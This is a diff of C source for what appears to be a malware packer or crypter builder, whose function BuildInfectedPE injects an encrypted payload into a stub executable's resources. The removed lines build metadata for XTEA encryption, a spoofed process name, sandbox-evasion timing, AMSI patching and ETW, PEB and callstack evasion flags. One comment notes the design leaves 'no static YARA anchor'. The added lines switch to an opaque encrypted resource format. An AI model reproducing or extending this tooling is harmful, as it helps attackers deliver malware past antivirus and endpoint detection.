@@ -1,7 +1,5 @@
 #include "PeBuilder.h"
-#include "OpsecFlags.h"
 #include "StubMorph.h"
-#include "Xtea.h"
 #include <stdio.h>
 #include <string.h>
 #include <wincrypt.h>
@@ -52,17 +50,7 @@ BOOL WriteBufferToFile(const char* filePath, const BYTE* inBuffer, DWORD inSize)
 // Note: Authenticode hash covers .rsrc — payload must be embedded BEFORE signing.
 
 BOOL BuildInfectedPE(const char* stubPath, const char* outputPath,
-                     const BYTE* payloadBuffer, SIZE_T payloadSize,
-                     ULONG originalDecompressedSize, DWORD mutatedStubSize,
-                     DWORD decodedBlobSize,
-                     const DWORD key_salt[4], const BYTE dll_indices[3],
-                     DWORD exportHash, const char* pExportArg,
-                     const char* pSpoofExe,
-                     const char* pSemaphoreName,
-                     DWORD sleepFwdMs,
-                     DWORD uptimeMin,
-                     DWORD hammerMs,
-                     DWORD opsecFlags)
+                     const BYTE* resourceBuffer, SIZE_T resourceSize)
 {
     printf("[*] Preparing Output Image: %s\n", outputPath);
 
@@ -110,92 +98,23 @@ BOOL BuildInfectedPE(const char* stubPath, const char* outputPath,
     }
     HeapFree(GetProcessHeap(), 0, pStubBuf);
 
-    // Resource layout: [entropy-shaped XTEA blob (2x decoded size)][PAYLOAD_METADATA]
-    // sizeof(PAYLOAD_METADATA) = 280, verified at compile time in PeBuilder.h.
-    DWORD dwPayloadSize     = (DWORD)payloadSize;
-    DWORD totalResourceSize = dwPayloadSize + (DWORD)sizeof(PAYLOAD_METADATA);
+    if (!resourceBuffer || resourceSize == 0 || resourceSize > 0xFFFFFFFFu) {
+        printf("[!] Invalid v2 resource package.\n");
+        DeleteFileA(outputPath);
+        return FALSE;
+    }
 
+    DWORD totalResourceSize = (DWORD)resourceSize;
     BYTE* resPayload = (BYTE*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, totalResourceSize);
     if (!resPayload) {
         printf("[!] Error allocating memory for resource package.\n");
         DeleteFileA(outputPath);   /* do not leave a stub-only PE behind */
         return FALSE;
     }
-
-    // A. Entropy-shaped (encoded) XTEA blob at offset 0.
-    memcpy(resPayload, payloadBuffer, payloadSize);
-
-    // B. Fill metadata struct immediately after the blob.
-    //    HeapAlloc(HEAP_ZERO_MEMORY) already zeroed the buffer — string fields
-    //    (exportArg, spoof_exe) are implicitly null-terminated and zero-padded.
-    PAYLOAD_METADATA* pMeta = (PAYLOAD_METADATA*)(resPayload + dwPayloadSize);
-
-    memcpy(pMeta->key_salt, key_salt, sizeof(pMeta->key_salt));
-
-    pMeta->dll_idx[0] = dll_indices[0];
-    pMeta->dll_idx[1] = dll_indices[1];
-    pMeta->dll_idx[2] = dll_indices[2];
-    pMeta->pad        = 0;
-
-    pMeta->origSize   = (DWORD)originalDecompressedSize;
-    pMeta->stubSize   = mutatedStubSize;
-    pMeta->blobSize   = decodedBlobSize;  /* DECODED size — Stub derives encoded = blobSize*2 */
-    pMeta->exportHash = exportHash;
-
-    if (pExportArg && *pExportArg) {
-        size_t argLen = strlen(pExportArg);
-        if (argLen > sizeof(pMeta->exportArg) - 1) argLen = sizeof(pMeta->exportArg) - 1;
-        memcpy(pMeta->exportArg, pExportArg, argLen);
-    }
-
-    if (pSpoofExe && *pSpoofExe) {
-        size_t nameLen = strlen(pSpoofExe);
-        if (nameLen > sizeof(pMeta->spoof_exe) - 1) nameLen = sizeof(pMeta->spoof_exe) - 1;
-        memcpy(pMeta->spoof_exe, pSpoofExe, nameLen);
-    }
-
-    if (pSemaphoreName && *pSemaphoreName) {
-        size_t semLen = strlen(pSemaphoreName);
-        if (semLen > sizeof(pMeta->semaphore_name) - 1) semLen = sizeof(pMeta->semaphore_name) - 1;
-        memcpy(pMeta->semaphore_name, pSemaphoreName, semLen);
-    }
-    pMeta->sleep_fwd_ms = sleepFwdMs;
-    pMeta->uptime_min   = uptimeMin;
-    pMeta->hammer_ms    = hammerMs;
-
-    // OPSEC_FLAG_NO_TLS (bit 3) is a plain runtime flag: the Stub reads it from
-    // the metadata and exits via Loader_Die(45) when the callback latched a hit.
-    pMeta->flags = opsecFlags;
-
-    // Per-build magic — XOR of the four key_salt words.
-    // Stub re-derives this from key_salt to locate the block.
-    // No fixed value → no static YARA anchor possible.
-    DWORD magic = key_salt[0] ^ key_salt[1] ^ key_salt[2] ^ key_salt[3];
-    pMeta->magic = magic;
-
-    /* Encrypt the sensitive tail (exportArg .. flags) in place.  key_salt and
-     * magic stay plaintext — the Stub needs them to locate the block and derive
-     * the key.  Everything else (export argument, spoofed process name, semaphore
-     * name, tuning, flag bitmask) no longer appears in the file as plaintext. */
-    Xtea_CryptMetadata((PBYTE)pMeta + METADATA_ENC_OFFSET, METADATA_ENC_LENGTH, key_salt);
+    memcpy(resPayload, resourceBuffer, resourceSize);
 
     printf("[*] Beginning Resource Update for .rsrc injection...\n");
-    printf("[*] XTEA key salt: %08X %08X %08X %08X  magic: %08X\n",
-           key_salt[0], key_salt[1], key_salt[2], key_salt[3], magic);
-    printf("[*] DLL preset indices: %u, %u, %u\n",
-           dll_indices[0], dll_indices[1], dll_indices[2]);
-    if (exportHash)
-        printf("[*] DLL export hash: 0x%08X  arg: \"%s\"\n",
-               exportHash, (pExportArg && *pExportArg) ? pExportArg : "(none)");
-    printf("[*] OPSEC flags: 0x%08X%s%s%s%s%s%s%s%s\n", opsecFlags,
-           (opsecFlags & OPSEC_FLAG_NO_ETW)          ? "  no-etw"       : "",
-           (opsecFlags & OPSEC_FLAG_NO_CALLSTACK)     ? "  no-callstack" : "",
-           (opsecFlags & OPSEC_FLAG_NO_PEB)           ? "  no-peb"       : "",
-           (opsecFlags & OPSEC_FLAG_NO_TLS)           ? "  no-tls"       : "",
-           (opsecFlags & OPSEC_FLAG_MODULE_OVERLOAD)  ? "  overload"     : "",
-           (opsecFlags & OPSEC_FLAG_KEEP_ALIVE)       ? "  keep-alive"   : "",
-           (opsecFlags & OPSEC_FLAG_SHOW_CONSOLE)     ? "  show-console" : "",
-           (opsecFlags & PAYLOAD_FLAG_AMSI_PATCH)     ? "  amsi"         : "  no-amsi");
+    printf("[*] v2 resource: %lu bytes (records + AEAD footer)\n", totalResourceSize);
 
     // 2. Open Resource Editor
     HANDLE hUpdate = BeginUpdateResourceA(outputPath, FALSE);
